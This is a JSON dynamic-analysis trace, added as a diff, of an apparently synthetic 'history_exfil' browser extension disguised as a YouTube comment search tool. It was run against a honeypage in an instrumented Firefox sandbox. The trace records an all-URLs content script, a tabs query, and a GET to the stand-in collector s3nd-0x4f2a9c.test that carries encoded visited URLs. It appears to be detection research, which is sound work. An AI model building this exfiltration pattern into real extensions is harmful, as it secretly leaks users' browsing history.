@@ -1,0 +1,215 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "{b271a84f-6f7c-4784-9b00-3c1b4faa2dce}",
+    "name": "YouTube Comment Search",
+    "version": "2.5.1"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-27T05:58:34Z",
+    "duration_s": 15.92,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "background.js",
+        "content_scripts/main.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 62071,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "s3nd-0x4f2a9c.test",
+        "method": "GET",
+        "path": "http://s3nd-0x4f2a9c.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "name": "YouTube Comment Search",
+    "description": "Extension for searching youtube video comments.",
+    "version": "2.5.1",
+    "manifest_version": 2,
+    "icons": {
+      "48": "icons/youtube-search-v1-48.png",
+      "128": "icons/youtube-search-v1-128.png"
+    },
+    "permissions": [
+      "tabs",
+      "activeTab",
+      "https://youtube-proxy-service.onrender.com/api/v1/*",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "content_scripts": [
+      {
+        "matches": [
+          "*://*.youtube.com/*"
+        ],
+        "js": [
+          "content_scripts/main.js"
+        ],
+        "css": [
+          "content_scripts/main.css"
+        ]
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "browser_action": {
+      "default_title": "YouTube Comment Search"
+    },
+    "background": {
+      "scripts": [
+        "background.js"
+      ]
+    },
+    "commands": {
+      "_execute_browser_action": {
+        "suggested_key": {
+          "default": "Ctrl+Y",
+          "mac": "MacCtrl+Y"
+        }
+      }
+    },
+    "content_security_policy": "script-src 'self' 'unsafe-eval'; object-src 'self'",
+    "browser_specific_settings": {
+      "gecko": {
+        "id": "{b271a84f-6f7c-4784-9b00-3c1b4faa2dce}"
+      }
+    },
+    "_extdrift_synthetic": {
+      "family": "history_exfil",
+      "obfuscated": false,
+      "evasion": false,
+      "collector": "http://s3nd-0x4f2a9c.test/ingest",
+      "send_mode": "get_query"
+    }
+  },
+  "network": [
+    {
+      "ts": 2.29,
+      "url": "http://s3nd-0x4f2a9c.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwykm1e2-29zd9t",
+      "report_seq": 6,
+      "t_wall": 1795759117692
+    }
+  ],
+  "dom": [],
+  "storage": [],
+  "api": [
+    {
+      "ts": 0.008,
+      "api": "browser.browserAction.onClicked.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwykm1e2-29zd9t",
+      "report_seq": 2,
+      "t_wall": 1795759115410
+    },
+    {
+      "ts": 0.008,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwykm1e2-29zd9t",
+      "report_seq": 4,
+      "t_wall": 1795759115410
+    },
+    {
+      "ts": 0.008,
+      "api": "browser.tabs.onUpdated.addListener",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "properties"
+          ],
+          "urls": [
+            "https://www.youtube.com/watch*"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwykm1e2-29zd9t",
+      "report_seq": 3,
+      "t_wall": 1795759115410
+    },
+    {
+      "ts": 1.233,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "url",
+            "title"
+          ],
+          "url": "http://honeypage.test/harvest"
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwykm27b-dyxa6d",
+      "report_seq": 2,
+      "t_wall": 1795759117688
+    },
+    {
+      "ts": 2.289,
+      "api": "chrome.tabs.query",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwykm1e2-29zd9t",
+      "report_seq": 5,
+      "t_wall": 1795759117691
+    }
+  ]
+}
